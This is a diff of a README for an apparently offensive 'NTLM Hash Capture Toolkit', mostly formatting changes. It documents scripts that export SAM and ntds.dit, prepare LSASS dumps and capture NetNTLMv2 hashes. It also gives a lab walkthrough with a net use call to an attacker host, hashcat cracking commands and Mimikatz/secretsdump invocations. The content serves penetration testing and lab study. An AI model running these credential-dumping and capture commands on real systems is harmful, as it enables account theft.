@@ -63,38 +63,49 @@
 
 1. **Clone the repository**
    ```powershell
-   git clone https://github.com/yourusername/ntlm-hash-capture-toolkit.git
-   cd ntlm-hash-capture-toolkit
+   git clone https://github.com/InfoSecAntara/NTLM-Hash-Capture-Toolkit/
+   cd NTLM-Hash-Capture-Toolkit
+   ```
+   
 Choose your scenario
 
 I have admin rights – extract system hashes
 
-powershell
+```
 .\Get-NTLMHashes.ps1 -Source SAM       # exports SAM + SYSTEM
 .\Get-NTLMHashes.ps1 -Source NTDS       # copies ntds.dit (DC only)
 .\Get-NTLMHashes.ps1 -Source LSASS      # creates LSASS dump instructions
+```
+
 I have no admin rights – perform low‑priv collection
-
-powershell
+```
 .\Get-NTLM-LowPriv.ps1 -Method All -StealthMode
+```
+
 I want to capture live NTLMv2 hashes now
-
-powershell
+```
 .\Capture-NTLM-Hashes.ps1 -Mode Responder -Duration 300
-I need a quick, quiet scan
+```
 
-powershell
+I need a quick, quiet scan
+```
 .\Get-NTLM-Minimal.ps1
+```
+
 Crack captured hashes
 After capturing hashes (e.g., from Capture-NTLM-Hashes.ps1), use Hashcat:
 
-bash
+```
 hashcat -m 5600 captured_hashes.txt rockyou.txt
+```
+
 📚 Detailed Script Usage
 1. Get-NTLMHashes.ps1
-text
+```
 SYNTAX
     Get-NTLMHashes.ps1 [[-Source] <String>] [[-OutputPath] <String>] [-NoExport]
+```
+
 PARAMETERS
     -Source        SAM | NTDS | LSASS | All (default: All)
     -OutputPath    Custom output file path
@@ -102,9 +113,11 @@ PARAMETERS
 Note: This script does not extract the actual hashes – it prepares the necessary files for tools like Impacket's secretsdump.py or Mimikatz.
 
 2. Get-NTLM-LowPriv.ps1
-text
+```
 SYNTAX
     Get-NTLM-LowPriv.ps1 [[-Method] <String>] [[-OutputPath] <String>] [-StealthMode]
+```
+
 PARAMETERS
     -Method        Network | Memory | Files | Registry | All (default: All)
     -OutputPath    Custom output directory
@@ -112,57 +125,63 @@ PARAMETERS
 Findings are saved to .\NTLM_Capture_<timestamp>\ as CSV/HTML reports.
 
 3. Capture-NTLM-Hashes.ps1
-text
+```
 SYNTAX
     Capture-NTLM-Hashes.ps1 [[-Mode] <String>] [[-Duration] <Int32>] [[-Interface] <String>] [[-OutputFile] <String>]
-PARAMETERS
+```
+
+- PARAMETERS
     -Mode      Responder | SMBRelay | Sniffing (default: Responder)
     -Duration  How long to listen (seconds) – default 300
     -Interface Network adapter name (for Responder mode)
     -OutputFile File to save captured hashes
-Responder Mode: Starts a PowerShell HTTP listener that forces NTLM authentication.
-
-SMBRelay Mode: Provides instructions for Impacket’s ntlmrelayx.py.
-
-Sniffing Mode: Attempts to sniff raw packets for NTLMSSP (requires admin).
+    
+- Responder Mode: Starts a PowerShell HTTP listener that forces NTLM authentication.
+- SMBRelay Mode: Provides instructions for Impacket’s ntlmrelayx.py.
+- Sniffing Mode: Attempts to sniff raw packets for NTLMSSP (requires admin).
 
 4. Get-NTLM-Minimal.ps1
-text
+```
 SYNTAX
     Get-NTLM-Minimal.ps1 [[-OutputPath] <String>]
+```
+
 PARAMETERS
     -OutputPath    Custom output directory (default: ".\NTLM_Results")
 Runs a fast, focused scan of user files and registry. Outputs two CSV files: File_Findings.csv and Registry_Findings.csv.
 
-🧪 Lab Testing Scenario
+## 🧪 Lab Testing Scenario
 Attacker VM (Windows, no admin needed):
 
-powershell
+```
 .\Capture-NTLM-Hashes.ps1 -Mode Responder -Duration 120
 Victim VM (or same machine in another window):
+```
 
-cmd
+```
 net use \\ATTACKER-NAME\IPC$
 Attacker console displays captured NetNTLMv2 hash and saves it to captured_hashes.txt.
+```
 
 Crack offline:
-
-bash
+```
 hashcat -m 5600 captured_hashes.txt rockyou.txt
+```
+
 🧰 External Tools Integration
-Tool	Purpose	Integration
-Impacket	Offline hash extraction	secretsdump.py -sam sam.save -system system.save LOCAL
-Mimikatz	LSASS memory hash extraction	sekurlsa::logonpasswords
-Responder	LLMNR/NBT-NS poisoning	Use alongside Get-NTLM-LowPriv.ps1 instructions.
-Inveigh	PowerShell spoofer	Invoke-Inveigh -ConsoleOutput Y
-Hashcat	NetNTLMv2 password cracking	hashcat -m 5600 hash.txt wordlist.txt
-🧑‍⚖️ Legal & Ethical Guidelines
+| Tool | Purpose | Integration |
+|------|---------|-------------|
+| **Impacket** | Offline hash extraction | `secretsdump.py -sam sam.save -system system.save LOCAL` |
+| **Mimikatz** | LSASS memory hash extraction |	`sekurlsa::logonpasswords` |
+| **Responder** | LLMNR/NBT-NS poisoning	| Use alongside `Get-NTLM-LowPriv.ps1 instructions.` |
+| **Inveigh** | PowerShell spoofer | `Invoke-Inveigh -ConsoleOutput Y` |
+| **Hashcat** | NetNTLMv2 password cracking | `hashcat -m 5600 hash.txt wordlist.txt` |
+
+## 🧑‍⚖️ Legal & Ethical Guidelines
 This toolkit is designed exclusively for:
 
-Penetration testers with written authorization.
+- Penetration testers with written authorization.
+- Security researchers in isolated lab environments.
+- Defenders testing their own network’s resilience.
 
-Security researchers in isolated lab environments.
-
-Defenders testing their own network’s resilience.
-
-You MUST NOT use these scripts against any system without explicit permission. Always follow your organization’s Rules of Engagement and local laws.
+# You MUST NOT use these scripts against any system without explicit permission. Always follow your organization’s Rules of Engagement and local laws.
